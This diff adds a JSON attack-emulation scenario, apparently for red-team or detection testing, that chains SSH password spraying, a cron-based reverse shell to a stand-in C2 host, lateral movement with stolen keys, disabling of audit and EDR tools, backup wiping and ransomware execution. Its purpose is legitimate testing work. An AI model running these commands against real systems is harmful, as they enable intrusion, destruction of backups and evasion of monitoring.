@@ -1,0 +1,116 @@
+{
+  "scenario_name": "SSH Brute Force to Ransomware Deployment",
+  "description": "Attacker conducts credential brute-forcing against SSH services, gains access, moves laterally across internal servers, and deploys ransomware to encrypt critical data.",
+  "steps": [
+    {
+      "step": 1,
+      "tactic": "Initial Access",
+      "description": "Perform password spraying against SSH services exposed on the internet to gain access with a common weak credential.",
+      "technique": "T1110.003 - Password Spraying",
+      "parameters": {
+        "tool": "hydra",
+        "command": "hydra -L users.txt -p Summer2024! -t 4 ssh://203.0.113.10",
+        "target": "203.0.113.10:22",
+        "password_list": [
+          "Summer2024!",
+          "Welcome1!",
+          "Admin123!"
+        ],
+        "valid_credential": "deploy:Summer2024!"
+      }
+    },
+    {
+      "step": 2,
+      "tactic": "Discovery",
+      "description": "Enumerate system information, logged-in users, and running services to understand the environment and identify high-value targets.",
+      "technique": "T1082 - System Information Discovery",
+      "parameters": {
+        "commands": [
+          "uname -a",
+          "hostname",
+          "id",
+          "ps aux",
+          "df -h",
+          "cat /etc/os-release"
+        ],
+        "purpose": "profile target system for next-stage payload selection"
+      }
+    },
+    {
+      "step": 3,
+      "tactic": "Persistence",
+      "description": "Add a malicious cron job to re-establish the reverse shell every 5 minutes to survive reboots and connection drops.",
+      "technique": "T1053.003 - Cron",
+      "parameters": {
+        "cron_entry": "*/5 * * * * /bin/bash -c 'bash -i >& /dev/tcp/c2.attacker.io/4444 0>&1'",
+        "cron_file": "/etc/cron.d/.sysd",
+        "persistence_method": "write to /etc/cron.d/ as root"
+      }
+    },
+    {
+      "step": 4,
+      "tactic": "Lateral Movement",
+      "description": "Use harvested SSH private keys to pivot from the compromised deploy server to the internal database and backup servers.",
+      "technique": "T1021.004 - SSH",
+      "parameters": {
+        "command": "ssh -i /home/deploy/.ssh/id_rsa dbadmin@192.168.10.20",
+        "key_source": "/home/deploy/.ssh/id_rsa",
+        "target_hosts": [
+          "192.168.10.20 (db-server)",
+          "192.168.10.30 (backup-server)"
+        ],
+        "pivot_method": "SSH agent forwarding"
+      }
+    },
+    {
+      "step": 5,
+      "tactic": "Defense Evasion",
+      "description": "Disable security logging and endpoint detection tools to avoid triggering alerts during ransomware deployment.",
+      "technique": "T1562.001 - Disable or Modify Tools",
+      "parameters": {
+        "commands": [
+          "systemctl stop auditd",
+          "systemctl disable auditd",
+          "pkill -f ossec",
+          "pkill -f falcon-sensor"
+        ],
+        "targets": [
+          "auditd",
+          "OSSEC HIDS",
+          "CrowdStrike Falcon"
+        ]
+      }
+    },
+    {
+      "step": 6,
+      "tactic": "Impact",
+      "description": "Delete volume shadow copies and disable system recovery to prevent victim from restoring encrypted files.",
+      "technique": "T1490 - Inhibit System Recovery",
+      "parameters": {
+        "commands": [
+          "rm -rf /var/backups/*",
+          "wipe -rf /mnt/backup/",
+          "sed -i '/backup/d' /etc/crontab"
+        ],
+        "targets": [
+          "/var/backups/",
+          "/mnt/backup/"
+        ],
+        "purpose": "prevent file restoration after encryption"
+      }
+    },
+    {
+      "step": 7,
+      "tactic": "Impact",
+      "description": "Deploy ransomware binary to encrypt all data files on compromised servers and drop ransom note.",
+      "technique": "T1486 - Data Encrypted for Impact",
+      "parameters": {
+        "ransomware_binary": "/tmp/.update_mgr",
+        "command": "chmod +x /tmp/.update_mgr && /tmp/.update_mgr --target /home /var/www /srv /mnt",
+        "encrypted_extension": ".l0ck3d",
+        "ransom_note": "/tmp/README_DECRYPT.txt",
+        "encryption_algorithm": "AES-256 + RSA-4096 key wrapping"
+      }
+    }
+  ]
+}
